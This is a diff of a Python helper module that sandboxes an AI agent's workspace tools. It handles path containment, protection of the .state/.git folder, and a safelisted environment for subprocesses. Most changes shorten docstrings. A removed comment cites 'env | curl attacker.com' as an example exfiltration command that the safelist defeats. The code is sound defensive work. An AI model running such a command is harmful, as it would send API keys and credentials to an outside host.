@@ -1,11 +1,7 @@
-"""Helpers shared by every workspace tool.
+"""Helpers shared by the workspace tools.
 
-Path resolution is the load-bearing concern: the agent supplies
-relative paths in tool arguments, and we MUST keep them anchored
-inside the workspace root regardless of ``..`` segments or absolute
-prefixes. This is **advisory** -- the container / chroot is the real
-sandbox boundary -- but it gives a clean :class:`BadRequestError` to
-the LLM when it tries something obviously wrong.
+Path resolution keeps the agent's paths inside the workspace root. It is advisory (the container or chroot is the real
+boundary) and gives the model a clean :class:`BadRequestError`.
 """
 
 from __future__ import annotations
@@ -15,22 +11,13 @@ from pathlib import Path
 
 from primer.model.except_ import BadRequestError
 
-#: How much of an unbounded source one tool result may retain (bytes).
-#: Mirrors the outer tool-result truncation the agent runtime applies
-#: (``primer/agent/tool_manager.py``: 2000 lines / 50 KiB), so a tool
-#: that reads an unbounded source (an ``exec`` pipe, a file) keeps at
-#: most what the runtime would have shown anyway -- and discards the
-#: rest at the source instead of buffering it in the API process.
+#: The most one tool result keeps of an unbounded source (the runtime's outer truncation is 2000 lines / 50 KiB); the
+#: rest is discarded at the source instead of buffered in the API process.
 TOOL_RESULT_CAP_BYTES = 50 * 1024
 
 
 def resolve_workspace_path(root: Path, rel: str) -> Path:
-    """Resolve ``rel`` against ``root``; reject paths that escape.
-
-    Returns the absolute path. The path doesn't have to exist; the
-    caller decides what to do (read raises NotFoundError, write
-    creates parents, etc.).
-    """
+    """``rel`` resolved against ``root`` (it need not exist); a path that escapes is refused."""
     if not rel:
         raise BadRequestError("path must be non-empty")
     if "\x00" in rel:
@@ -47,20 +34,10 @@ def resolve_workspace_path(root: Path, rel: str) -> Path:
 
 
 def inside_tree(root: Path, tree_rel: str, target: Path) -> bool:
-    """Whether ``target`` is the workspace directory ``tree_rel``
-    (root-relative) or inside it.
+    """Whether ``target`` is the root-relative folder ``tree_rel`` or inside it.
 
-    The check behind the reserved trees, and behind the agent-facing
-    ``write`` / ``edit`` tools' refusal of ``.state/.git``: primer's own
-    per-turn commit reads that directory, so a file planted there is
-    parsed by the API process later. Compares against the REAL directory with
-    :func:`os.path.samefile`, not a string prefix: on a case-insensitive
-    filesystem (macOS APFS) ``.state/.GIT/...`` and ``.state/./.git/...``
-    reach the same directory, and a symlink inside the workspace pointing
-    into it must be refused too; walking ``target`` and every ancestor up
-    to ``root`` covers all three. When the directory does not exist
-    yet (a fresh root), the resolved-path containment check answers for
-    it.
+    Behind the reserved trees and the write and edit tools' refusal of ``.state/.git``. It compares the REAL folder
+    (``os.path.samefile`` over ``target`` and every ancestor), not a string prefix; a missing folder is checked by path.
     """
     git_dir = root / tree_rel
     try:
@@ -93,10 +70,7 @@ def workspace_relative(root: Path, absolute: Path) -> str | None:
         return None
 
 
-# Variables we copy from the parent process when constructing a
-# subprocess environment. Anything outside this set (notably API keys,
-# DB credentials, and other application secrets) is dropped so an LLM
-# command like ``env | curl attacker.com`` cannot exfiltrate them.
+# Only these parent variables reach a subprocess; API keys, database credentials and other secrets are dropped.
 _ENV_PASSTHROUGH = frozenset({
     "PATH",
     "HOME",
@@ -130,12 +104,7 @@ _ENV_PASSTHROUGH = frozenset({
 
 
 def _curated_subprocess_env() -> dict[str, str]:
-    """Copy only the safelisted variables from the parent environment.
-
-    Used by the agent-facing ``exec`` tool AND by primer's own git
-    subprocesses (``primer/workspace/local/state.py``): a command or a
-    planted git hook must never see the API process's credentials.
-    """
+    """The safelisted parent variables: no command, and no git hook, may see the API process's credentials."""
     return {k: v for k, v in os.environ.items() if k in _ENV_PASSTHROUGH}
 
 
